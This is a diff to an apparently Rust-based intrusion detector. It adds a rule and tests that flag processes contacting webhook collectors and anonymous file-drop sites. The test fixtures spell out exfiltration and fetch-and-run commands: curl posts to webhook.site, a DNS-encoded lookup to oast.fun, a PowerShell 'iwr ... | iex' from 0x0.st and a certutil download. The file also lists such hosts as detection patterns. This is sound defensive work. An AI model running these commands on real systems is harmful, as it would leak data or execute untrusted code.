@@ -5,6 +5,8 @@
 //! pipe they read, which file lies behind their standard input) is noted as
 //! they start, and put together in the next pass.
 
+use super::arguments::Told;
+use super::code;
 use super::places::{self, Places};
 use super::starts::{arguments, called};
 use super::{shown, without_numbers, Memory};
@@ -17,6 +19,7 @@ use std::time::{Duration, Instant};
 use tripvex_common::{Finding, ProcInfo, Severity};
 
 pub const RULE: &str = super::starts::UPLOAD_RULE;
+pub const DROP_RULE: &str = "net.drop_site";
 
 /// Those that turn many files into one, or a database into a file.
 pub const PACKERS: &[&str] = &[
@@ -142,7 +145,8 @@ pub fn host(u: &str) -> String {
     } else {
         u.split(':').next().unwrap_or("")
     };
-    clip(&h.to_ascii_lowercase(), 100)
+    // (No name is longer. What counts most stands at its end.)
+    clip(&h.to_ascii_lowercase(), 253)
 }
 
 /// Is this word an address? It has no `https://`, and in a command line that
@@ -626,11 +630,17 @@ fn copies(args: &[&str], short: &str, long: &[&str]) -> Sends {
 
 /// `None`: not a program that sends, or not known what.
 fn sends(p: &ProcInfo) -> Option<Sends> {
+    asked(p)
+        .filter(|s| s.input || s.descriptor.is_some() || s.from.is_some() || !s.files.is_empty())
+}
+
+/// The same with those that only fetch, or send what stands in the command.
+fn asked(p: &ProcInfo) -> Option<Sends> {
     let args = arguments(p);
     if args.is_empty() {
         return None;
     }
-    let s = match called(p).as_str() {
+    Some(match called(p).as_str() {
         "curl" => curl(&args),
         "wget" => wget(&args),
         "nc" | "ncat" | "netcat" | "nc.openbsd" | "nc.traditional" => netcat(&args),
@@ -708,9 +718,117 @@ fn sends(p: &ProcInfo) -> Option<Sends> {
             s
         }
         _ => return None,
+    })
+}
+
+// -------------------------------------------------------------- drop sites
+
+/// Keep what they are sent, for whoever made the address.
+const COLLECT: &[&str] = &[
+    "webhook.site",
+    "dnshook.site",
+    "pipedream.net",
+    "requestbin.net",
+    "requestcatcher.com",
+    "requestrepo.com",
+    "interact.sh",
+    "interactsh.com",
+    "oast.pro",
+    "oast.live",
+    "oast.site",
+    "oast.online",
+    "oast.fun",
+    "oast.me",
+    "burpcollaborator.net",
+    "oastify.com",
+];
+/// Hand out files that anybody can leave there.
+const HAND_OUT: &[&str] = &[
+    "transfer.sh",
+    "file.io",
+    "0x0.st",
+    "bashupload.com",
+    "temp.sh",
+    "x0.at",
+    "chunk.io",
+    "ufile.io",
+    "uploadfiles.io",
+    "filebin.net",
+    "gofile.io",
+    "catbox.moe",
+];
+
+/// Is this host one of those sites, or below one? Which, and does it collect?
+fn drop_site(host: &str) -> Option<(&'static str, bool)> {
+    let host = host.trim_end_matches('.');
+    let is = |site: &&&str| {
+        host.strip_suffix(**site)
+            .is_some_and(|h| h.is_empty() || h.ends_with('.'))
     };
-    let any = s.input || s.descriptor.is_some() || s.from.is_some() || !s.files.is_empty();
-    any.then_some(s)
+    let of = |list: &'static [&'static str]| list.iter().find(is).copied();
+    of(COLLECT)
+        .map(|s| (s, true))
+        .or_else(|| of(HAND_OUT).map(|s| (s, false)))
+}
+
+/// The hosts that a program was told to contact.
+fn contacts(p: &ProcInfo) -> Vec<String> {
+    let name = called(p);
+    let words = || p.cmdline.split_whitespace().skip(1);
+    // The addresses in a program that stands in the arguments.
+    let in_code = || {
+        let words = p
+            .cmdline
+            .split(|c: char| c.is_whitespace() || "\"'`(),;<>|".contains(c));
+        words.filter(|w| w.contains("://")).map(host).collect()
+    };
+    match name.as_str() {
+        "aria2c" | "http" | "https" | "xh" | "certutil" | "bitsadmin" => {
+            words().map(host).collect()
+        }
+        // (What is looked up can hold what is sent.)
+        "dig" | "nslookup" | "host" | "drill" | "ping" => words().map(host).collect(),
+        "powershell" | "pwsh" => in_code(),
+        n if code::interpreter(n) => {
+            let given = code::given(n, &words().collect::<Vec<_>>());
+            match given {
+                Some((code::Given::Code(_), _)) => in_code(),
+                _ => Vec::new(),
+            }
+        }
+        // (A shell starts these: they are judged themselves.)
+        _ => asked(p).map_or_else(Vec::new, |s| [s.hosts, s.via].concat()),
+    }
+}
+
+/// A program is told to contact a site where anybody can leave something for
+/// somebody else, and nobody knows who.
+pub fn dropped(p: &ProcInfo) -> Option<Told> {
+    let (host, (site, collects)) = contacts(p)
+        .into_iter()
+        .find_map(|h| drop_site(&h).map(|s| (h, s)))?;
+    let name = called(p);
+    let (title, what) = match collects {
+        true => (
+            format!("{name} contacts {site}, a site that keeps what it is sent"),
+            "Anybody can make an address there without an account, and read what arrives.",
+        ),
+        false => (
+            format!("{name} contacts {site}, a site for passing on files"),
+            "Anybody can put a file there without an account.",
+        ),
+    };
+    let host = clip(&host, 200);
+    let finding = procs::base(DROP_RULE, Severity::Medium, title, p)
+        .detail(format!("{name} was told to contact {host}. {what} Intruders send out results and fetch scripts like this; a server has few reasons to. Developers who test something do it too: each site is reported once for each user and program."))
+        .ev("destination", &host)
+        .ev("site", site);
+    let key = format!("{name}|{site}");
+    Some(Told {
+        finding,
+        key,
+        hide: Vec::new(),
+    })
 }
 
 // ------------------------------------------------------------ what is packed
@@ -1513,6 +1631,110 @@ mod tests {
     }
 
     #[test]
+    fn sites_where_anybody_can_leave_something_for_somebody() {
+        let site = |exe: &str, cmd: &str| {
+            let t = dropped(&p(9, 1, exe, cmd))?;
+            assert_eq!(t.finding.severity, Severity::Medium, "never more");
+            Some((t.key, t.finding.evidence["destination"].clone()))
+        };
+        let long = format!("{}.oast.fun", ["a".repeat(60), "b".repeat(60)].join("."));
+        for (cmd, key, host) in [
+            (
+                "curl https://webhook.site/ab-12",
+                "curl|webhook.site",
+                "webhook.site",
+            ),
+            (
+                "curl -sd out=root webhook.site/ab",
+                "curl|webhook.site",
+                "webhook.site",
+            ),
+            (
+                "curl -T x.tgz https://transfer.sh/x",
+                "curl|transfer.sh",
+                "transfer.sh",
+            ),
+            (
+                "curl --resolve a.example.com:443:x.oast.pro https://a.example.com/",
+                "curl|oast.pro",
+                "x.oast.pro",
+            ),
+            (
+                "curl -x http://x.oast.pro:80 https://a.example.com/",
+                "curl|oast.pro",
+                "x.oast.pro",
+            ),
+            (
+                "wget -qO- http://AB.Oast.Fun./x",
+                "wget|oast.fun",
+                "ab.oast.fun.",
+            ),
+            (
+                "dig +short c2VjcmV0.oast.fun @192.0.2.1",
+                "dig|oast.fun",
+                "c2vjcmv0.oast.fun",
+            ),
+            (&*format!("curl https://{long}/"), "curl|oast.fun", &*long),
+            (
+                "http POST webhook.site/x a=b",
+                "http|webhook.site",
+                "webhook.site",
+            ),
+            (
+                "nc x.requestcatcher.com 80",
+                "nc|requestcatcher.com",
+                "x.requestcatcher.com",
+            ),
+            (
+                "python3 -c import urllib.request as u;u.urlopen('https://webhook.site/x')",
+                "python3|webhook.site",
+                "webhook.site",
+            ),
+            (
+                "pwsh -c iwr(\"https://0x0.st/a.ps1\")|iex",
+                "pwsh|0x0.st",
+                "0x0.st",
+            ),
+        ] {
+            let exe = format!("/usr/bin/{}", cmd.split(' ').next().unwrap());
+            assert_eq!(site(&exe, cmd), Some((key.into(), host.into())), "{}", cmd);
+        }
+        let windows = [
+            ("curl", "curl.exe -o x https://temp.sh/a"),
+            (
+                "certutil",
+                "certutil.exe -urlcache -f https://temp.sh/a b.exe",
+            ),
+        ];
+        for (name, cmd) in windows {
+            let exe = format!(r"C:\Windows\System32\{}.exe", name);
+            assert_eq!(site(&exe, cmd).unwrap().0, format!("{}|temp.sh", name));
+        }
+        for cmd in [
+            "curl https://hooks.slack.com/services/x",
+            "curl https://discord.com/api/webhooks/x",
+            "curl https://api.github.com/x",
+            "curl https://hc-ping.com/x",
+            "curl https://webhook.site.example.com/",
+            "curl https://mywebhook.site/",
+            "curl https://example.com/?u=webhook.site",
+            "curl -o webhook.site https://example.com/",
+            "grep -r webhook.site /etc",
+            "python3 /srv/x.py https://webhook.site/x",
+            // (Its child is judged.)
+            "sh -c curl https://webhook.site/x",
+            "curl",
+        ] {
+            let exe = format!("/usr/bin/{}", cmd.split(' ').next().unwrap());
+            assert_eq!(site(&exe, cmd), None, "{}", cmd);
+        }
+        let mut f = dropped(&p(9, 1, "/usr/bin/curl", "curl https://file.io/x")).unwrap();
+        assert!(f.finding.title.ends_with("a site for passing on files"));
+        f = dropped(&p(9, 1, "/usr/bin/curl", "curl https://oast.me/x")).unwrap();
+        assert!(f.finding.title.ends_with("keeps what it is sent"));
+    }
+
+    #[test]
     fn what_a_command_sends() {
         for (cmd, file) in [
             ("curl -T x.tgz http://192.0.2.1/", "x.tgz"),
@@ -1921,10 +2143,11 @@ mod tests {
             kind_of(t, t.as_bytes());
             let name = r.of(&[
                 "curl", "wget", "nc", "socat", "openssl", "ssh", "scp", "rsync", "telnet", "tar",
-                "busybox",
+                "busybox", "dig", "pwsh", "python3",
             ]);
             let p = anything::process(r, name, t);
             sends(&p);
+            dropped(&p);
             packs(&p);
         });
     }
